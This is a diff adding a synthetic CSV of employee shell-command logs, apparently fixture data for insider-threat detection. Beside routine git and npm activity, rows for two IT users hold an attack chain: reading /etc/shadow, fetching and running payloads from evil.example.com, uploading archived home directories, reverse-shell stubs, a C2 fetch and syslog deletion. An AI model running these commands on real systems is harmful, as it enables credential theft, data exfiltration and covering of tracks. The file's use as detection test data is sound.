@@ -1,0 +1,42 @@
+username,email,department,timestamp,command,hostname
+alice,alice@company.com,Engineering,2024-01-15 09:10:00,git pull origin main,dev-machine-01
+alice,alice@company.com,Engineering,2024-01-15 09:15:00,npm install,dev-machine-01
+alice,alice@company.com,Engineering,2024-01-15 10:35:00,npm run test,dev-machine-01
+alice,alice@company.com,Engineering,2024-01-16 09:25:00,git commit -m "fix bug",dev-machine-01
+alice,alice@company.com,Engineering,2024-01-17 11:05:00,git push origin main,dev-machine-01
+bob,bob@company.com,Finance,2024-01-15 09:35:00,ls /finance,finance-ws-01
+bob,bob@company.com,Finance,2024-01-15 10:00:00,cat /finance/q1_report.xlsx,finance-ws-01
+bob,bob@company.com,Finance,2024-01-16 10:05:00,cp /finance/invoices/jan.pdf /tmp/,finance-ws-01
+charlie,charlie@company.com,IT,2024-01-15 02:20:00,cat /etc/passwd,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:21:00,cat /etc/shadow,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:22:00,nmap -sS 192.168.1.0/24,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:23:00,nc -lvp 4444,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:24:00,wget http://evil.example.com/payload.sh,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:25:00,chmod 777 /tmp/payload.sh,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:26:00,bash /tmp/payload.sh,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:28:00,tar czf /tmp/exfil.tar.gz /home,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:29:00,curl -X POST http://evil.example.com/upload -F file=@/tmp/exfil.tar.gz,server-01
+charlie,charlie@company.com,IT,2024-01-15 02:30:00,rm -rf /tmp/payload.sh,server-01
+charlie,charlie@company.com,IT,2024-01-16 23:50:00,sudo su,server-02
+charlie,charlie@company.com,IT,2024-01-16 23:52:00,python -c "import socket,subprocess,os;...",server-02
+diana,diana@company.com,HR,2024-01-15 08:35:00,ls /hr,hr-ws-01
+diana,diana@company.com,HR,2024-01-15 09:05:00,cp /hr/salary_2024.xlsx /tmp/,hr-ws-01
+diana,diana@company.com,HR,2024-01-16 09:05:00,cp /hr/financial/payroll_q4.xlsx /tmp/,hr-ws-01
+diana,diana@company.com,HR,2024-01-17 09:00:00,rm -rf /hr/employee_records_backup,hr-ws-01
+eve,eve@company.com,Marketing,2024-01-15 09:35:00,ls /marketing,mkt-ws-01
+eve,eve@company.com,Marketing,2024-01-15 10:05:00,cp /marketing/campaign_q1.pptx /tmp/review.pptx,mkt-ws-01
+eve,eve@company.com,Marketing,2024-01-16 09:20:00,git pull,mkt-ws-01
+frank,frank@company.com,IT,2024-01-15 22:16:00,sudo su,server-03
+frank,frank@company.com,IT,2024-01-15 22:17:00,cat /etc/shadow,server-03
+frank,frank@company.com,IT,2024-01-15 22:18:00,nmap -sV 10.0.0.0/8,server-03
+frank,frank@company.com,IT,2024-01-15 22:20:00,wget http://attacker.example.com/tool,server-03
+frank,frank@company.com,IT,2024-01-15 22:22:00,chmod 777 /tmp/tool,server-03
+frank,frank@company.com,IT,2024-01-16 01:20:00,perl -e "use Socket;...",server-04
+frank,frank@company.com,IT,2024-01-16 01:22:00,dd if=/dev/sda of=/tmp/disk.img,server-04
+frank,frank@company.com,IT,2024-01-16 01:28:00,curl -s http://c2.example.com/cmd,server-04
+frank,frank@company.com,IT,2024-01-16 01:30:00,rm -rf /var/log/syslog,server-04
+frank,frank@company.com,IT,2024-01-16 03:05:00,tar czf /tmp/output.tar.gz /backup,server-04
+frank,frank@company.com,IT,2024-01-16 03:10:00,base64 /tmp/output.tar.gz > /tmp/encoded.txt,server-04
+grace,grace@company.com,Engineering,2024-01-15 09:05:00,git pull origin main,dev-machine-02
+grace,grace@company.com,Engineering,2024-01-15 11:05:00,npm run build,dev-machine-02
+grace,grace@company.com,Engineering,2024-01-16 10:05:00,git status,dev-machine-02
